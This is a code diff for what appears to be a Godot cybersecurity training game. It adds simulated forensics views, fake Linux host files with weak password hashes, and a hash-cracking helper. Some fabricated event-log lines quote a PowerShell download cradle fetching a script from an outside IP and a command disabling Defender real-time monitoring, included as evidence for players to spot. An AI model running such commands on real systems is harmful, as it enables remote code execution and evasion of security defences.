@@ -1802,6 +1802,8 @@ func _build_cyber() -> void:
 		_event("09:52:18", "Application", 1134, "Information", "acme-cert-01", "Certificate expiry monitor: the default certificate on port 443 expires in 12 days."),
 		_event("09:44:03", "Firewall", 5157, "Warning", "dmz-fw-01", "Inbound port scan from 203.0.113.45 was blocked at the DMZ firewall."),
 		_event("09:31:27", "Security", 4688, "Information", machine_name, "A new process has been created: powershell.exe -nop -w hidden -enc <base64>."),
+		_event("09:31:29", "PowerShell", 4104, "Warning", machine_name, "Script block logging captured a download cradle: IEX (New-Object Net.WebClient).DownloadString('http://185.220.101.45/a.ps1')."),
+		_event("09:33:02", "PowerShell", 800, "Information", machine_name, "Pipeline execution details: Get-MpPreference | Set-MpPreference -DisableRealtimeMonitoring $true (attempt blocked by policy)."),
 		_event("09:12:55", "Security", 4720, "Information", "dc-01", "A user account was created: svc_temp_admin, created by a.johnson."),
 		_event("08:58:34", "Security", 4624, "Information", "vpn-gw-01", "An account was successfully logged on from 203.0.113.78 (VPN)."),
 		_event("08:41:19", "Application", 404, "Information", "acme-web-01", "Repeated request to /admin/login returned 404 (18 attempts in 5 minutes)."),
@@ -2331,6 +2333,15 @@ func delete_item(path: String) -> bool:
 		deny("delete", path)
 		return false
 	parent["children"].erase(String(target["name"]).to_lower())
+	deleted_files.push_front({
+		"path": path,
+		"name": String(target.get("name", path.get_file())),
+		"size": int(String(target.get("content", "")).length()),
+		"by": session_user(),
+		"when": sim_clock_text(),
+	})
+	while deleted_files.size() > 32:
+		deleted_files.pop_back()
 	files_changed.emit(parent_path(path))
 	return true
 
@@ -6118,6 +6129,13 @@ var chat_sent := 0
 
 var _career_ready := false
 var _web_ready := false
+# The shared internet: a search index that joins a username, a paste and a
+# company page, plus the browser history the forensics view reads.
+var web_index: Array = []
+var web_history: Array = []
+var usb_history: Array = []
+var deleted_files: Array = []
+var _internet_ready := false
 
 func _build_career() -> void:
 	if _career_ready:
@@ -6871,6 +6889,211 @@ func _build_web() -> void:
 	], [_lnk("Back to the mail", "invoices/secure/pay")])
 
 	_merge_pack_web()
+	_merge_internet()
+
+# --- Shared internet ------------------------------------------------------
+# The pages in content/internet.json are content, not code: one search engine,
+# one paste site, a code host, a company page and a profile that all name the
+# same person, so a name found in one place leads to the others.
+func _merge_internet() -> void:
+	if _internet_ready:
+		return
+	_internet_ready = true
+	var data := _load_internet_json()
+	if data.is_empty():
+		return
+	for raw in data.get("sites", []):
+		var site: Dictionary = raw
+		site["tint"] = Color(String(site.get("tint", "#8b9dff")))
+		web_sites.append(site)
+	for raw in data.get("pages", []):
+		var page: Dictionary = raw
+		var key := String(page.get("key", ""))
+		if key == "" or web_pages.has(key):
+			continue
+		var blocks: Array = []
+		for raw_block in page.get("blocks", []):
+			var block: Dictionary = raw_block
+			match String(block.get("t", "p")):
+				"h":
+					blocks.append(_blk_h(String(block.get("text", ""))))
+				"li":
+					blocks.append(_blk_li(String(block.get("text", ""))))
+				"kv":
+					blocks.append(_blk_kv(String(block.get("k", "")), String(block.get("v", ""))))
+				"code":
+					blocks.append(_blk_code(String(block.get("text", ""))))
+				_:
+					blocks.append(_blk_p(String(block.get("text", ""))))
+		var links: Array = []
+		for raw_link in page.get("links", []):
+			var link: Dictionary = raw_link
+			links.append(_lnk(String(link.get("label", "")), String(link.get("to", ""))))
+		web_pages[key] = {
+			"site": String(page.get("site", "")),
+			"path": String(page.get("path", "/")),
+			"title": String(page.get("title", key)),
+			"tag": String(page.get("tag", "Public website")),
+			"blocks": blocks,
+			"links": links,
+			"study": "",
+			"kind": String(page.get("kind", "page")),
+			"user": String(page.get("user", "")),
+			"domain": String(page.get("domain", "")),
+		}
+	for raw in data.get("index", []):
+		web_index.append(raw)
+
+func _load_internet_json() -> Dictionary:
+	var path := "res://content/internet.json"
+	if not FileAccess.file_exists(path):
+		return {}
+	var file := FileAccess.open(path, FileAccess.READ)
+	if file == null:
+		return {}
+	var text := file.get_as_text()
+	file.close()
+	var parsed: Variant = JSON.parse_string(text)
+	if typeof(parsed) != TYPE_DICTIONARY:
+		return {}
+	return parsed as Dictionary
+
+func _web_url(key: String) -> String:
+	var page := web_page(key)
+	if page.is_empty():
+		return ""
+	var site := web_site(String(page.get("site", "")))
+	return "http://" + String(site.get("url", "")) + String(page.get("path", "/"))
+
+func _web_hit(key: String) -> Dictionary:
+	var page := web_page(key)
+	return {
+		"key": key,
+		"title": String(page.get("title", key)),
+		"tag": String(page.get("tag", "")),
+		"url": _web_url(key),
+		"user": String(page.get("user", "")),
+	}
+
+# A search is a join, not a filter: the index maps a name or domain to the
+# pages that mention it, then the page text catches anything else.
+func web_search(query: String) -> Array:
+	_build_web()
+	var needle := query.strip_edges().to_lower()
+	if needle == "":
+		return []
+	var hits: Array = []
+	var seen: Dictionary = {}
+	for raw in web_index:
+		var entry: Dictionary = raw
+		var term := String(entry.get("term", "")).to_lower()
+		if term == "" or not (term.contains(needle) or needle.contains(term)):
+			continue
+		for raw_key in entry.get("pages", []):
+			var key := String(raw_key)
+			if seen.has(key) or web_page(key).is_empty():
+				continue
+			seen[key] = true
+			hits.append(_web_hit(key))
+	for key in web_pages.keys():
+		if seen.has(String(key)):
+			continue
+		var page: Dictionary = web_pages[key]
+		var hay := "%s %s %s %s" % [String(page.get("title", "")), String(page.get("tag", "")), String(page.get("user", "")), String(page.get("domain", ""))]
+		for raw_block in page.get("blocks", []):
+			var block: Dictionary = raw_block
+			hay += " " + String(block.get("text", "")) + " " + String(block.get("v", ""))
+		if hay.to_lower().contains(needle):
+			seen[String(key)] = true
+			hits.append(_web_hit(String(key)))
+		if hits.size() >= 8:
+			break
+	return hits
+
+# The browser records every page it opens. The forensics view reads this list,
+# so the player can see what the simulated analyst actually visited.
+func note_web_visit(key: String) -> void:
+	if key == "":
+		return
+	var page := web_page(key)
+	if page.is_empty():
+		return
+	if not web_history.is_empty() and String((web_history[0] as Dictionary).get("key", "")) == key:
+		return
+	web_history.push_front({
+		"key": key,
+		"title": String(page.get("title", key)),
+		"url": _web_url(key),
+		"kind": String(page.get("kind", "page")),
+		"when": sim_clock_text(),
+	})
+	while web_history.size() > 40:
+		web_history.pop_back()
+
+func note_usb_event(device: String, action: String, path: String) -> void:
+	usb_history.push_front({
+		"device": device,
+		"action": action,
+		"path": path,
+		"user": session_user(),
+		"when": sim_clock_text(),
+	})
+	while usb_history.size() > 24:
+		usb_history.pop_back()
+
+func _build_forensics() -> void:
+	if not usb_history.is_empty():
+		return
+	usb_history = [
+		{"device": "SanDisk Ultra 32GB", "action": "connected", "path": "E:\\", "user": username, "when": "Yesterday 19:02"},
+		{"device": "SanDisk Ultra 32GB", "action": "file written", "path": "E:\\invoice_88213.pdf.exe", "user": username, "when": "Yesterday 19:04"},
+		{"device": "SanDisk Ultra 32GB", "action": "disconnected", "path": "E:\\", "user": username, "when": "Yesterday 19:11"},
+	]
+
+func _forensics_images() -> Array:
+	var out: Array = []
+	for raw in evidence:
+		var row: Dictionary = raw
+		if String(row.get("kind", "")) not in ["file", "hash"]:
+			continue
+		out.append({"name": String(row.get("title", "")), "hash": String(row.get("detail", "")).substr(0, 32), "when": String(row.get("when", ""))})
+	return out
+
+# Read-only: this view computes what the machine already holds and never writes.
+func forensics_report() -> Dictionary:
+	_build_web()
+	_build_forensics()
+	var browser: Array = []
+	for raw in web_history:
+		browser.append((raw as Dictionary).duplicate(true))
+	var linux: Array = []
+	var ips: Array = remote_state.keys()
+	ips.sort()
+	for raw_ip in ips:
+		var ip := String(raw_ip)
+		var host := host_by_ip(ip)
+		if host.is_empty():
+			continue
+		var shadow := remote_shadow_rows(ip)
+		var keys := remote_authorized_keys(ip, String(host.get("users", ["user"])[0]) if not (host["users"] as Array).is_empty() else "user")
+		linux.append({
+			"ip": ip,
+			"hostname": String(host.get("hostname", ip)),
+			"accounts": shadow.size(),
+			"hashes": shadow,
+			"sudo": remote_sudoers(ip),
+			"cron": remote_cron_rows(ip).size(),
+			"keys": keys,
+			"auth": remote_auth_lines(ip).size(),
+		})
+	return {
+		"browser": browser,
+		"usb": usb_history.duplicate(true),
+		"deleted": deleted_files.duplicate(true),
+		"linux": linux,
+		"images": _forensics_images(),
+		"read_only": true,
+	}
 
 func _add_console_pages() -> void:
 	# The admin consoles are interactive in the Browser: the page here only offers the address, title and framing.
@@ -8252,7 +8475,7 @@ func _cloud_after_fix(kind: String, id: String, message: String) -> String:
 const SAVE_FILE := "session.save"
 # Saves move forward, never sideways: a file written by an older build is
 # upgraded key by key, and only a file from a newer build is refused.
-const SAVE_VERSION := 12
+const SAVE_VERSION := 13
 const SAVE_MIN_VERSION := 3
 const MIN_BRIGHTNESS := 15
 const SHIFT_START_MIN := 9 * 60
@@ -8692,6 +8915,40 @@ func _build_remote_host(host: Dictionary) -> Dictionary:
 	var log_text := "# SOC sensor log for " + String(host["hostname"]) + " (" + String(host["ip"]) + ")\n"
 	log_text += "\n".join(PackedStringArray(lines)) + "\n"
 	_remote_file(log, "soc-sensor.log", log_text)
+	# The Linux depth lives in the files a real host keeps: shadow hashes, the
+	# sudo policy, cron jobs, the journal and the deploy key that was trusted.
+	var shadow_text := "root:" + "Company123".sha256_text() + ":19871:0:99999:7:::\n"
+	var shadow_words: Array = ["changeme", "backup", "service"]
+	var shadow_index := 0
+	for u in users:
+		var word := String(shadow_words[shadow_index % shadow_words.size()])
+		shadow_index += 1
+		var digest := word.md5_text() if shadow_index == 1 else (word.sha1_text() if shadow_index == 2 else word.sha256_text())
+		shadow_text += "%s:%s:19872:0:99999:7:::\n" % [String(u), digest]
+	var shadow := _remote_file(etc, "shadow", shadow_text)
+	shadow["mode"] = "640"
+	shadow["owner"] = "root"
+	_remote_file(etc, "sudoers", "Defaults requiretty\nroot ALL=(ALL:ALL) ALL\n%sudo ALL=(ALL:ALL) ALL\n")
+	var cron_d := _remote_folder(etc, "cron.d")
+	_remote_file(cron_d, "telemetry", "*/5 * * * * root /opt/telemetry/push.sh >/dev/null 2>&1\n")
+	_remote_file(cron_d, "backup", "17 2 * * * root /usr/local/bin/nightly-backup.sh\n")
+	_remote_file(etc, "hosts.allow", "sshd: 10.50.4.0/24\n")
+	var journal_folder := _remote_folder(log, "journal")
+	var journal_text := "-- Journal begins on " + machine_name + " --\n"
+	journal_text += "17:02:11 %s systemd[1]: Started telemetry-agent.service — endpoint telemetry.\n" % String(host["hostname"])
+	journal_text += "17:02:12 %s telemetry-agent[812]: connected to collector 10.50.4.5:5044\n" % String(host["hostname"])
+	journal_text += "18:04:02 %s systemd[1]: Stopping telemetry-agent.service...\n" % String(host["hostname"])
+	journal_text += "18:04:02 %s systemd[1]: telemetry-agent.service: Succeeded.\n" % String(host["hostname"])
+	journal_text += "18:04:03 %s systemd[1]: Stopped telemetry-agent.service — endpoint telemetry.\n" % String(host["hostname"])
+	journal_text += "18:07:40 %s sshd[1402]: Failed password for invalid user admin from 185.220.101.45 port 51422 ssh2\n" % String(host["hostname"])
+	_remote_file(journal_folder, "app.log", journal_text)
+	var auth_text := ""
+	auth_text += "Dec 11 18:07:40 %s sshd[1402]: Failed password for invalid user admin from 185.220.101.45 port 51422 ssh2\n" % String(host["hostname"])
+	auth_text += "Dec 11 18:07:44 %s sshd[1402]: Connection closed by invalid user admin 185.220.101.45 port 51422 [preauth]\n" % String(host["hostname"])
+	auth_text += "Dec 11 18:12:02 %s sshd[1510]: Accepted publickey for %s from 10.50.4.20 port 60122 ssh2: ED25519 SHA256:8f2a\n" % [String(host["hostname"]), owner]
+	_remote_file(log, "auth.log", auth_text)
+	var ssh_dir := _remote_folder(_remote_folder(home, owner), ".ssh")
+	_remote_file(ssh_dir, "authorized_keys", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI8f2a2c9deploykey deploy@WORKSTATION\n")
 	for entry in host["files"]:
 		_remote_place(root, String(entry["path"]), String(entry["content"]))
 	if _host_serves_web(host):
@@ -8711,6 +8968,7 @@ func _build_remote_host(host: Dictionary) -> Dictionary:
 		})
 		index += 1
 	remote_accounts_out.append({"name": "root", "full": "root", "type": "Administrator", "enabled": true, "password": REMOTE_PASSWORD})
+	_remote_seed_meta(root, owner)
 	var seed := _host_seed(String(host["ip"]))
 	return {
 		"root": root,
@@ -8728,6 +8986,159 @@ func _host_serves_web(host: Dictionary) -> bool:
 		if port in [80, 443, 8080, 8090, 8443] and String(p["state"]) == "open":
 			return true
 	return false
+
+# Every node on a Linux host carries a mode and an owner, set once when the
+# tree is built and changed only by chmod and chown.
+func _remote_seed_meta(node: Dictionary, owner_name: String) -> void:
+	if not node.has("mode"):
+		node["mode"] = "755" if node["type"] == "folder" else "644"
+	if not node.has("owner"):
+		node["owner"] = owner_name
+	if node["type"] != "folder":
+		return
+	var kids: Dictionary = node["children"]
+	for key in kids.keys():
+		_remote_seed_meta(kids[key], owner_name)
+
+func remote_mode(ip: String, path: String) -> String:
+	var node := remote_resolve(ip, path)
+	if node.is_empty():
+		return ""
+	return String(node.get("mode", "755" if node["type"] == "folder" else "644"))
+
+func remote_owner(ip: String, path: String) -> String:
+	var node := remote_resolve(ip, path)
+	if node.is_empty():
+		return ""
+	return String(node.get("owner", "root"))
+
+func remote_chmod(ip: String, path: String, mode: String) -> String:
+	var clean := mode.strip_edges()
+	if clean.length() < 3 or clean.length() > 4 or not clean.is_valid_int():
+		return "chmod: invalid mode '%s'." % mode
+	for i in range(clean.length()):
+		if int(clean.substr(i, 1)) > 7:
+			return "chmod: invalid mode '%s' (octal digits 0-7 only)." % mode
+	var node := remote_resolve(ip, path)
+	if node.is_empty():
+		return "chmod: cannot access '%s': No such file or directory" % path
+	node["mode"] = clean
+	log_event("Endpoint", 9001, "Information", String(host_by_ip(ip).get("hostname", ip)), "%s changed the mode of %s to %s." % [session_user(), path, clean])
+	return ""
+
+func remote_chown(ip: String, path: String, owner_name: String) -> String:
+	var clean := owner_name.strip_edges()
+	if clean == "":
+		return "chown: an owner is required."
+	var node := remote_resolve(ip, path)
+	if node.is_empty():
+		return "chown: cannot access '%s': No such file or directory" % path
+	node["owner"] = clean
+	log_event("Endpoint", 9001, "Information", String(host_by_ip(ip).get("hostname", ip)), "%s changed the owner of %s to %s." % [session_user(), path, clean])
+	return ""
+
+func remote_shadow_rows(ip: String) -> Array:
+	var text := remote_read_file(ip, "/etc/shadow")
+	var out: Array = []
+	for raw_line in text.split("\n"):
+		var line := String(raw_line).strip_edges()
+		if line == "" or line.begins_with("#"):
+			continue
+		var parts := line.split(":", true)
+		if parts.size() < 2:
+			continue
+		var digest := String(parts[1])
+		var kind := ""
+		if digest.length() == 32:
+			kind = "MD5"
+		elif digest.length() == 40:
+			kind = "SHA-1"
+		elif digest.length() == 64:
+			kind = "SHA-256"
+		if kind == "":
+			continue
+		out.append({"user": String(parts[0]), "digest": digest, "kind": kind})
+	return out
+
+func remote_crack_shadow(ip: String) -> Dictionary:
+	var found: Array = []
+	var rows := remote_shadow_rows(ip)
+	for raw in rows:
+		var row: Dictionary = raw
+		var word := crack_digest(String(row["digest"]))
+		if word == "":
+			continue
+		found.append({"user": String(row["user"]), "word": word, "kind": String(row["kind"])})
+	return {"tried": rows.size(), "found": found}
+
+func remote_sudoers(ip: String) -> Array:
+	var out: Array = []
+	for raw_line in remote_read_file(ip, "/etc/sudoers").split("\n"):
+		var line := String(raw_line).strip_edges()
+		if line == "" or line.begins_with("#"):
+			continue
+		out.append(line)
+	return out
+
+# A standard account is refused by name. The refusal is the lesson, so it
+# names the group that would grant the right.
+func remote_sudo_check(ip: String, account: String) -> Dictionary:
+	var host := host_by_ip(ip)
+	var users: Array = host.get("users", [])
+	if account == "root":
+		return {"allowed": true, "reason": "root holds all rights in /etc/sudoers."}
+	if not users.is_empty() and String(users[0]) == account:
+		return {"allowed": true, "reason": account + " holds all rights in /etc/sudoers."}
+	return {"allowed": false, "reason": "%s is not in the sudoers file. This incident will be reported." % account}
+
+func remote_journal(ip: String, unit: String, limit: int) -> Array:
+	var out: Array = []
+	var needle := unit.strip_edges().to_lower()
+	for raw_line in remote_read_file(ip, "/var/log/journal/app.log").split("\n"):
+		var line := String(raw_line)
+		if line.strip_edges() == "":
+			continue
+		if needle != "" and not line.to_lower().contains(needle):
+			continue
+		out.append(line)
+	if out.size() > limit:
+		out = out.slice(out.size() - limit)
+	return out
+
+func remote_auth_lines(ip: String) -> Array:
+	var out: Array = []
+	for raw_line in remote_read_file(ip, "/var/log/auth.log").split("\n"):
+		var line := String(raw_line).strip_edges()
+		if line == "":
+			continue
+		out.append(line)
+	return out
+
+func remote_cron_rows(ip: String) -> Array:
+	var out: Array = []
+	var folder := remote_resolve(ip, "/etc/cron.d")
+	if folder.is_empty() or folder["type"] != "folder":
+		return out
+	var names: Array = (folder["children"] as Dictionary).keys()
+	names.sort()
+	for raw_name in names:
+		var node: Dictionary = (folder["children"] as Dictionary)[raw_name]
+		for raw_line in String(node.get("content", "")).split("\n"):
+			var line := String(raw_line).strip_edges()
+			if line == "" or line.begins_with("#"):
+				continue
+			out.append({"file": "/etc/cron.d/" + String(node.get("name", "")), "schedule": line})
+	return out
+
+func remote_authorized_keys(ip: String, account: String) -> Array:
+	var out: Array = []
+	var path := "/home/%s/.ssh/authorized_keys" % account
+	for raw_line in remote_read_file(ip, path).split("\n"):
+		var line := String(raw_line).strip_edges()
+		if line == "" or line.begins_with("#"):
+			continue
+		out.append(line)
+	return out
 
 func _remote_child(parent: Dictionary, name: String) -> Dictionary:
 	var kids: Dictionary = parent["children"]
@@ -9078,6 +9489,10 @@ func _reset_session() -> void:
 	cloud = {}
 	cloud_fixes = {}
 	_cloud_ready = false
+	_internet_ready = false
+	web_history = []
+	usb_history = []
+	deleted_files = []
 	campaign = {}
 	firewall_rules = []
 	scheduled_tasks = []
@@ -9396,6 +9811,11 @@ func _migrate_step(data: Dictionary, from: int) -> void:
 			data["backup"] = {}
 		if typeof(data.get("cloud")) != TYPE_DICTIONARY:
 			data["cloud"] = {}
+	if from < 13:
+		# v13 added the browser history, USB history and deleted-file list the
+		# forensics view reads. An older save opens with none of it.
+		if typeof(data.get("forensics")) != TYPE_DICTIONARY:
+			data["forensics"] = {}
 
 func _payload() -> Dictionary:
 	return {
@@ -9441,6 +9861,7 @@ func _payload() -> Dictionary:
 		"incident_events": incident_events.duplicate(true),
 		"backup": {"jobs": backup_jobs.duplicate(true), "encrypted": encrypted_paths.duplicate(), "applied": ransomware_applied},
 		"cloud": {"assets": cloud.duplicate(true), "fixes": cloud_fixes.duplicate(true)},
+		"forensics": {"browser": web_history.duplicate(true), "usb": usb_history.duplicate(true), "deleted": deleted_files.duplicate(true)},
 		"firewall": firewall_rules.duplicate(true),
 		"schedule": scheduled_tasks.duplicate(true),
 		"campaign": campaign.duplicate(true),
@@ -9522,6 +9943,17 @@ func _apply_saved(data: Dictionary) -> void:
 	var denied = data.get("denied_paths")
 	if typeof(denied) == TYPE_ARRAY:
 		denied_paths = (denied as Array).duplicate()
+	var forensics_data = data.get("forensics")
+	if typeof(forensics_data) == TYPE_DICTIONARY:
+		var saved_browser = (forensics_data as Dictionary).get("browser")
+		if typeof(saved_browser) == TYPE_ARRAY:
+			web_history = (saved_browser as Array).duplicate(true)
+		var saved_usb = (forensics_data as Dictionary).get("usb")
+		if typeof(saved_usb) == TYPE_ARRAY:
+			usb_history = (saved_usb as Array).duplicate(true)
+		var saved_deleted = (forensics_data as Dictionary).get("deleted")
+		if typeof(saved_deleted) == TYPE_ARRAY:
+			deleted_files = (saved_deleted as Array).duplicate(true)
 	var shell_data = data.get("shell")
 	if typeof(shell_data) == TYPE_DICTIONARY:
 		var marks = (shell_data as Dictionary).get("pdf_bookmarks")
